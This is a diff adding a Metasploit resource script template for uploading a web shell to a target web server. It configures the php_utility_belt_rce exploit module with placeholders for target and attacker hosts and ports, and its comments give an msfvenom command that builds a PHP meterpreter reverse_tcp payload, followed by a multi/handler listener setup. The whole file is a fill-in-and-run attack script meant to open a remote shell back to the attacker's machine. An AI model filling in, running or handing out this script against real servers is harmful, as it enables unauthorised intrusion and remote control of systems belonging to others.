@@ -1,0 +1,35 @@
+# Metasploit Resource Script - Web Shell Upload Template
+# Usage: msfconsole -r web_shell_upload_template.rc
+#
+# FILL IN THE FOLLOWING PLACEHOLDERS:
+# {{RHOST}} - Target web server IP address
+# {{RPORT}} - Target web server port (e.g., 80, 8080)
+# {{TARGETURI}} - Upload page URI (e.g., /upload.php, /admin/upload)
+# {{LHOST}} - Your local IP address (attacker machine)
+# {{LPORT}} - Your local port for reverse connection (e.g., 4444)
+# {{SSL}} - Use SSL/HTTPS (true/false)
+
+# Example for PHP file upload vulnerability
+use exploit/unix/webapp/php_utility_belt_rce
+set RHOSTS {{RHOST}}
+set RPORT {{RPORT}}
+set TARGETURI {{TARGETURI}}
+set LHOST {{LHOST}}
+set LPORT {{LPORT}}
+set SSL {{SSL}}
+
+# Verify options
+show options
+
+# Optional: Uncomment to run automatically
+# exploit
+
+# Alternative: Generic PHP reverse shell handler
+# Generate payload first:
+# msfvenom -p php/meterpreter/reverse_tcp LHOST={{LHOST}} LPORT={{LPORT}} -f raw > shell.php
+# Then upload manually and set up handler:
+# use exploit/multi/handler
+# set PAYLOAD php/meterpreter/reverse_tcp
+# set LHOST {{LHOST}}
+# set LPORT {{LPORT}}
+# exploit
